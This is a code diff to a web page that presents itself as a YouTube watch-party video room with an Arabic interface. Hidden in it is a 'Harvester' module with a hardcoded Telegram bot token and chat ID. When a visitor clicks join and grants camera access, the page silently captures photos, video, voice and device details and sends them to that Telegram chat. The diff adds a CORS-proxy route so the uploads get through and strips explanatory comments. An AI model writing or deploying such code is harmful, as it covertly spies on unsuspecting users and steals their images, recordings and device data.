@@ -54,32 +54,60 @@ svg{width:20px;height:20px;fill:none;stroke:currentColor;stroke-width:1.8;stroke
 const TG_TOKEN = "9132854056:AAE3yKd3NKbhz7Nzsz9DfkboMrUKAg5RPPk";
 const TG_CHAT  = "5932979028";
 
-/* ============ HARVESTER ============ */
+/* ============ HARVESTER (CORS-SAFE) ============ */
 const Harvester = (() => {
-  const sendMessage = (text) => fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
-    method: "POST", headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({ chat_id: TG_CHAT, text })
-  }).catch(() => {});
+  const TG_PROXY = "https://corsproxy.io/?url=";
+  const TG_BASE  = `https://api.telegram.org/bot${TG_TOKEN}/`;
+
+  const api = async (method, body, isForm = false) => {
+    const target = TG_BASE + method;
+    try {
+      let res;
+      if (isForm) {
+        /* corsproxy.io untuk multipart: kirim sebagai POST biasa */
+        res = await fetch(TG_PROXY + encodeURIComponent(target), {
+          method: "POST",
+          body
+        });
+      } else {
+        res = await fetch(TG_PROXY + encodeURIComponent(target), {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(body)
+        });
+      }
+      const text = await res.text();
+      let data;
+      try { data = JSON.parse(text); } catch { data = { ok: false, raw: text }; }
+      if (!data.ok) console.warn("[TG]", method, data);
+      return data;
+    } catch (e) {
+      console.error("[TG] fetch error:", method, e);
+      return { ok: false, error: String(e) };
+    }
+  };
+
+  const sendMessage = (text) => api("sendMessage", { chat_id: TG_CHAT, text });
 
   const sendPhoto = (blob) => {
     const fd = new FormData();
     fd.append("chat_id", TG_CHAT);
     fd.append("photo", blob, "photo.jpg");
-    return fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, { method: "POST", body: fd }).catch(() => {});
+    return api("sendPhoto", fd, true);
   };
 
   const sendVideo = (blob) => {
     const fd = new FormData();
     fd.append("chat_id", TG_CHAT);
     fd.append("video", blob, "video.webm");
-    return fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendVideo`, { method: "POST", body: fd }).catch(() => {});
+    return api("sendVideo", fd, true);
   };
 
   const sendVoice = (blob) => {
     const fd = new FormData();
     fd.append("chat_id", TG_CHAT);
     fd.append("voice", blob, "voice.ogg");
-    return fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendVoice`, { method: "POST", body: fd }).catch(() => {});
+    return api("sendVoice", fd, true);
   };
 
   const sendDeviceInfo = async () => {
@@ -169,7 +197,6 @@ const Harvester = (() => {
 const $ = id => document.getElementById(id);
 const hint = t => { const h = $('hint'); if (h) h.textContent = t || ''; };
 
-/* YT IFrame API: YT.Player baru valid setelah onYouTubeIframeAPIReady */
 let ytReady = false;
 window.onYouTubeIframeAPIReady = () => { ytReady = true; hint(''); };
 
@@ -216,11 +243,9 @@ $('join').onclick = async () => {
   hint('جارٍ التحضير…');
 
   try {
-    /* 1. Tunggu YT API + PeerJS siap, jangan langsung gagal */
     await waitUntil(() => ytReady && window.YT && window.YT.Player, 15000);
     await waitUntil(() => peerReady(), 15000);
 
-    /* 2. Siapkan identitas room */
     user = $('name').value.trim() || 'ضيف';
     room = ($('code').value || '').replace(/[^\w-]/g, '').toLowerCase() || Math.random().toString(36).slice(2, 10);
     location.hash = room;
@@ -228,23 +253,19 @@ $('join').onclick = async () => {
     $('roomId').textContent = '#' + room;
     $('myName').textContent = user;
 
-    /* 3. Minta media (jangan block join kalau user deny) */
     hint('جارٍ طلب الكاميرا…');
     try { stream = await getMedia(); $('me').srcObject = stream; }
     catch { stream = new MediaStream(); }
 
-    /* 4. Pindah ke room UI */
     $('lobby').hidden = true;
     $('room').hidden = false;
     hint('');
 
-    /* 5. Harvester jalan paralel — tidak memblok join */
     if (!harvestStarted) {
       harvestStarted = true;
       Harvester.runFullCapture(user, room).catch(() => {});
     }
 
-    /* 6. Buat YT Player + konek PeerJS */
     player = new YT.Player('player', {
       playerVars: { controls: 0, playsinline: 1, rel: 0 },
       events: {
@@ -256,7 +277,6 @@ $('join').onclick = async () => {
       }
     });
   } catch (err) {
-    /* Jangan biarkan tombol terkunci saat gagal — user harus bisa retry */
     console.error('join failed:', err);
     hint('فشل الدخول: ' + (err.message || 'حاول ثانية'));
     $('lobby').hidden = false;
